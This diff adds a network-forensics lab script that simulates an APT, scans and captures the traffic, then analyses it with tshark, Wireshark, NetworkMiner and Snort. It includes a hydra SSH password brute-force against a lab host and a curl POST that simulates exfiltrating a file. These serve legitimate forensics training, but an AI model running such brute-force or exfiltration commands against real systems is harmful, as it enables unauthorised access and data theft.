@@ -1,0 +1,45 @@
+Experiment 5 — Network Forensics: Simulated APT (Lab 5)
+
+# Terminal 1
+ip -brief addr
+mkdir -p ~/apt_lab && cd ~/apt_lab
+nmap -sn 192.168.56.0/24
+nmap -sS -sV -Pn -T4 192.168.56.100
+hydra -l msfadmin -P /usr/share/wordlists/fasttrack.txt ssh://192.168.56.100 -t 4
+
+mkdir -p ~/apt_lab/webroot
+nano ~/apt_lab/webroot/index.php
+<!-- APT Lab target page - start -->
+<h1>Lab Target</h1>
+<!-- APT Lab target page - end -->
+
+cd ~/apt_lab/webroot
+python3 -m http.server 8080 &
+
+# Terminal 2
+cd ~/apt_lab
+sudo tcpdump -i any -s 0 -w apt_capture.pcap -v
+
+# Terminal 3
+nmap -sS -sV -Pn -p 22,80,443,8080 127.0.0.1
+nano /tmp/exfil_test.txt
+# APT Lab exfiltration test data - start
+CONFIDENTIAL LAB DATA_12345
+# APT Lab exfiltration test data - end
+
+curl -X POST -F "file=@/tmp/exfil_test.txt" http://127.0.0.1:8080/upload
+pkill -f "http.server 8080"
+# Terminal 2 — Ctrl+C to stop tcpdump
+
+# Terminal 3
+tshark -r ~/apt_lab/apt_capture.pcap -t ad -T fields \
+  -e frame.time -e ip.src -e ip.dst -e _ws.col.Protocol -e _ws.col.Info > ~/apt_lab/timeline_raw.txt
+tshark -r ~/apt_lab/apt_capture.pcap -Y "http.request" -t ad -T fields \
+  -e frame.time -e ip.src -e ip.dst -e http.request.method -e http.request.uri -e http.user_agent
+
+wireshark ~/apt_lab/apt_capture.pcap &
+unzip /tmp/nm.zip -d ~/apt_lab/NetworkMiner
+# Open NetworkMiner.exe and load ~/apt_lab/apt_capture.pcap
+
+sudo snort -q -k none -c /etc/snort/snort.lua -R ~/apt_lab/local_apt.rules \
+  -r ~/apt_lab/apt_capture_eth.pcap -A alert_fast
